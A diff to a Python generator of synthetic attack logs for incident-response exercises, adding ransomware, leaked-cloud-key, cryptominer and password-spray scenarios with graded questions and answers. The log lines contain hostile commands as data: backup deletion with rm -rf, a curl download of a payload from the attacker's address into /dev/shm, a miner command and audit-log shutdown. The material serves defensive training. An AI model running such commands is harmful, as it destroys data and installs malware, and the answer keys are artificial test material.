@@ -2,7 +2,7 @@
 
 Only the traces of an attack are written (log lines); nothing here attacks anything.
 """
-from .world import SCANNER_IP
+from .world import CI_IP, CONSOLE, SCANNER_IP
 
 SCENARIOS = {}
 
@@ -298,4 +298,162 @@ def quiet_night(w):
             q("success", "How many of its attempts succeeded?", "number", "0", 20, "Search for Accepted from that address.", "None."),
             q("admin", "Who did the late-evening maintenance?", "text", who, 15, "sudo lines after 22:00.", "%s, as announced, from the usual address." % who),
             compromised(False, "Attempts are not a compromise. The right report is short and calm.")],
+    }
+
+
+@scenario("locked-files", "Every file is locked", 3)
+def locked_files(w):
+    r = w.rng
+    victim, ip = w.admin, w.outside[0]
+    t = w.at(r.randint(3, 4), r.randrange(50))           # after the nightly backup, which then is deleted too
+    for _ in range(r.randint(3, 5)):                     # too few failures for a brute-force rule
+        t = w.later(t, 20, 70)
+        w.ssh_fail(t, victim, ip, host="db01", step="guess")
+    login = t = w.later(t, 20, 70)
+    w.ssh_ok(t, victim, ip, "password", host="db01", step="login")
+    t = w.later(t, 60, 180)
+    w.sudo(t, victim, "/bin/bash", host="db01", step="root")
+    t = w.later(t, 60, 200)
+    w.proc(t, "root", "/usr/bin/systemctl", "systemctl stop postgresql", host="db01", step="stop")
+    t = w.later(t, 5, 20)
+    w.proc(t, "root", "/usr/bin/systemctl", "systemctl disable --now backup.timer", host="db01", step="stop")
+    t = w.later(t, 10, 40)
+    w.proc(t, "root", "/usr/bin/rm", "rm -rf /srv/backup", host="db01", step="backups")
+    tool = "/var/tmp/%s" % r.choice(["upd", "fsck2", "agent-x"])
+    t = w.later(t, 20, 60)
+    start = t
+    for folder in ("/srv/db", "/srv/share", "/home"):
+        w.proc(t, "root", tool, "%s --path %s" % (tool, folder), host="db01", step="lock")
+        t = w.later(t, 60, 240)
+    note = r.choice(["README_RESTORE.txt", "HOW_TO_RECOVER.txt", "YOUR_FILES.txt"])
+    w.proc(t, "root", "/usr/bin/cp", "cp /var/tmp/n /srv/share/%s" % note, host="db01", step="note")
+    return {
+        "briefing": "Monday morning: no file on db01 opens any more and the database does not start. Management asks one question first: "
+                    "are the backups still there? The nightly backup by the account backup runs at 02:30.",
+        "steps": [step("guess", "A few careful password guesses", "T1110.001"), step("login", "Login to an administrator account", "T1078", 15),
+                  step("root", "Root shell through sudo", "T1548.003"), step("stop", "Database and backup timer stopped", "T1489", 20),
+                  step("backups", "Backups deleted", "T1490", 25), step("lock", "Files encrypted", "T1486", 25), step("note", "Ransom note left", "T1491.001")],
+        "questions": [
+            q("user", "Through which account did they get in?", "text", victim, 10, "An Accepted password line on db01 in the night.", "%s logged in from %s." % (victim, ip)),
+            q("ip", "From which address?", "ip", ip, 10, "The same line.", "The person normally uses %s." % w.home[victim]),
+            q("backups", "Which directory with the backups was deleted?", "text", "/srv/backup", 20, "rm, run by root.", "It was deleted before the encryption, so that nothing could be restored."),
+            q("tool", "What is the full path of the program that encrypted the files?", "text", tool, 20, "One program, run on several folders.", "%s ran on /srv/db, /srv/share and /home." % tool),
+            q("start", "At what time (HH:MM) did the encryption start?", "time", hhmm(start), 15, "The first run of that program.", "At %s." % hhmm(start)),
+            q("note", "What is the file name of the note they left?", "text", note, 10, "It was copied at the very end.", "/srv/share/%s" % note),
+            compromised(True, "Backups deleted, files encrypted.")],
+    }
+
+
+@scenario("leaked-key", "The key in the repository", 3)
+def leaked_key(w):
+    r = w.rng
+    ip, agent = w.outside[0], "cloud-cli/2.15 (linux)"
+    t = w.at(r.randint(13, 18), r.randrange(40))
+    first = t
+    w.cloud(t, "ci-bot", ip, "GetCallerIdentity", agent=agent, step="use")
+    for action in ("ListUsers", "ListBuckets", "ListRoles"):
+        t = w.later(t, 3, 15)
+        w.cloud(t, "ci-bot", ip, action, agent=agent, step="look")
+    for action in ("CreateUser", "AttachAdminPolicy"):
+        t = w.later(t, 5, 20)
+        w.cloud(t, "ci-bot", ip, action, "svc-monitor", error="AccessDenied", agent=agent, step="denied")
+    victim = w.dev
+    t = w.later(t, 60, 200)
+    w.cloud(t, "ci-bot", ip, "CreateAccessKey", victim, agent=agent, step="key")
+    t = w.later(t, 20, 60)
+    w.cloud(t, victim, ip, "StopLogging", "audit-trail", agent=agent, step="log")
+    bucket = r.choice(["customer-exports", "hr-archive", "invoices"])
+    n = r.randint(9, 15)
+    for i in range(n):
+        t = w.later(t, 1, 6)
+        w.cloud(t, victim, ip, "GetObject", "%s/part-%02d.csv" % (bucket, i), agent=agent, step="take")
+    t = w.later(t, 20, 90)
+    w.cloud(t, victim, ip, "StartLogging", "audit-trail", agent=agent, step="log")
+    return {
+        "briefing": "A developer pushed a configuration file with a cloud key to a public repository and deleted it ten minutes later. "
+                    "The key belongs to the build account ci-bot, which normally works from %s. Look at cloud.jsonl: was the key used in time, and for what?" % CI_IP,
+        "steps": [step("use", "Leaked key tried out", "T1078.004", 15), step("look", "Account explored", "T1087.004", 10),
+                  step("denied", "Attempts that were refused", "T1098", 10), step("key", "New key made for a person", "T1098.001", 25),
+                  step("log", "Audit log switched off", "T1562.008", 20), step("take", "Data read from storage", "T1530", 20)],
+        "questions": [
+            q("ip", "From which address was the leaked key used?", "ip", ip, 10, "ci-bot normally comes from one address only.", "Everything else by ci-bot came from %s." % CI_IP),
+            q("first", "At what time (HH:MM) was it first used?", "time", hhmm(first), 10, "The first line by ci-bot from the other address.", "At %s, with GetCallerIdentity." % hhmm(first)),
+            q("person", "For which person was a new key created?", "text", victim, 20, "The action is CreateAccessKey.", "CreateAccessKey for %s gave the attacker a second, quieter way in." % victim),
+            q("denied", "How many of the attacker's requests were refused?", "number", "2", 10, "Result is AccessDenied.", "CreateUser and AttachAdminPolicy."),
+            q("bucket", "From which storage bucket was data taken?", "text", bucket, 15, "GetObject, after the new key. Ignore backup-bot.", "%d objects from %s." % (n, bucket)),
+            q("log", "Which action hid what came next?", "text", "StopLogging", 15, "It is about the audit trail.", "StopLogging, and StartLogging at the end."),
+            compromised(True, "The key was used, and data was read with a second key.")],
+    }
+
+
+@scenario("hot-cpu", "The fan that never stops", 2)
+def hot_cpu(w):
+    r = w.rng
+    ip, pool = w.outside[0], r.choice(["pool.example.net:3333", "stratum.example.org:4444", "mine.example.net:5555"])
+    t = w.at(r.randint(5, 9), r.randrange(50))
+    w.web(t, ip, "/api/debug/exec", 404, 153, method="POST", agent="python-requests/2.32", step="probe")
+    t = w.later(t, 10, 40)
+    hit = t
+    w.web(t, ip, "/api/items/import", 200, r.randint(20, 90), method="POST", agent="python-requests/2.32", step="exploit")
+    w.proc(w.later(t, 1, 1), "www-data", "/usr/bin/sh", "sh -c \"curl -s http://%s/k -o /dev/shm/kworkerd\"" % ip, parent="/usr/bin/python3", step="drop")
+    t = w.later(t, 3, 8)
+    w.proc(t, "www-data", "/usr/bin/chmod", "chmod 755 /dev/shm/kworkerd", parent="/usr/bin/sh", step="drop")
+    t = w.later(t, 1, 4)
+    w.proc(t, "www-data", "/usr/bin/pkill", "pkill -f xmr", parent="/usr/bin/sh", step="rivals")
+    runs = r.randint(4, 7)
+    for _ in range(runs):
+        t = w.later(t, 1500, 2100)
+        w.proc(t, "www-data", "/dev/shm/kworkerd", "/dev/shm/kworkerd -o %s -t 8" % pool, step="mine")
+    b = w.at(6, 15, r.randrange(60))
+    w.proc(b, "deploy", "/usr/bin/nice", "nice -n 19 python3 report_batch.py --threads 8")
+    return {
+        "briefing": "web01 has been at 100 % CPU since the morning. A colleague blames the report job of the account deploy, which starts at 06:15 and is meant to be heavy. "
+                    "Is that all?",
+        "steps": [step("probe", "Probing for a debug page", "T1595.002"), step("exploit", "Application accepts a malicious import", "T1190", 15),
+                  step("drop", "Program placed in shared memory", "T1105", 15), step("rivals", "Other miners killed", "T1489"),
+                  step("mine", "Cryptocurrency mining", "T1496", 25)],
+        "questions": [
+            q("tool", "What is the full path of the program that uses the CPU?", "text", "/dev/shm/kworkerd", 15, "Its name imitates a kernel thread, but kernel threads have no file.", "/dev/shm/kworkerd"),
+            q("pool", "To which host does it connect? (without the port)", "text", pool.split(":")[0], 15, "See its command line.", "-o %s is a mining pool." % pool),
+            q("ip", "Which address planted it?", "ip", ip, 10, "Look at what the web server was asked just before.", "It sent the POST to /api/items/import."),
+            q("page", "Which path of the web application was abused?", "text", "/api/items/import", 15, "A POST that returned 200, a second before the first command.", "/api/items/import"),
+            q("time", "At what time (HH:MM) was it abused?", "time", hhmm(hit), 10, "The time of that POST.", "At %s." % hhmm(hit)),
+            q("runs", "How many times was the program started?", "number", str(runs), 10, "Count the lines in process.jsonl whose Image is that file.", "%d times." % runs),
+            compromised(True, "The report job is harmless; the miner is not.")],
+    }
+
+
+@scenario("far-away", "The colleague far away", 3)
+def far_away(w):
+    r = w.rng
+    who = w.absent = w.people[3]
+    hotel, guess = w.outside[5], w.outside[0]
+    t = w.at(r.randint(6, 8), r.randrange(50))
+    tried = list(w.people)
+    r.shuffle(tried)
+    for name in tried:                                   # a spray on the console that MFA and wrong passwords stop
+        t = w.later(t, 40, 120)
+        w.cloud(t, name, guess, "ConsoleLogin", error="WrongPassword", agent="Mozilla/5.0", step="spray")
+    t = w.later(t, 60, 200)
+    blocked = tried[2]
+    w.cloud(t, blocked, guess, "ConsoleLogin", error="MfaFailed", agent="Mozilla/5.0", step="mfa")
+    t = w.at(r.randint(19, 21), r.randrange(50))
+    w.cloud(t, who, hotel, "ConsoleLogin", error="WrongPassword", agent=CONSOLE)
+    t = w.later(t, 15, 40)
+    login = t
+    w.cloud(t, who, hotel, "ConsoleLogin", mfa=True, agent=CONSOLE)
+    for target in ("handbook/travel.pdf", "releases/notes.txt"):
+        t = w.later(t, 30, 200)
+        w.cloud(t, who, hotel, "GetObject", target, mfa=True, agent=CONSOLE)
+    return {
+        "briefing": "An alarm reports an impossible journey: %s logged in from an unknown address in the evening. The team calendar says %s is at a conference this week. "
+                    "A second alarm reports failed logins in the morning. Decide whether an account was taken over." % (who, who),
+        "steps": [step("spray", "Passwords tried on the cloud console", "T1110.003", 20), step("mfa", "Right password, stopped by the second factor", "T1078.004", 25)],
+        "questions": [
+            q("ip", "Which address tried many accounts in the morning?", "ip", guess, 10, "Group failed ConsoleLogin lines by address.", "It tried every person, one after the other."),
+            q("blocked", "Whose password does that address know?", "text", blocked, 25, "One failure has a different reason from the others.", "MfaFailed means that the password was right. %s must change it today." % blocked),
+            q("hotel", "From which address did the travelling person log in?", "ip", hotel, 10, "An address that is neither the office nor the attacker.", "One typing mistake, then a login with the second factor."),
+            q("login", "At what time (HH:MM) was that login successful?", "time", hhmm(login), 10, "ConsoleLogin with Success in the evening.", "At %s." % hhmm(login)),
+            q("files", "How many objects did the travelling person read there?", "number", "2", 15, "GetObject from the same address.", "A travel guide and release notes: nothing sensitive."),
+            compromised(False, "The journey was real and used the second factor; the morning attack was stopped. Still, one password is known to somebody else.")],
     }
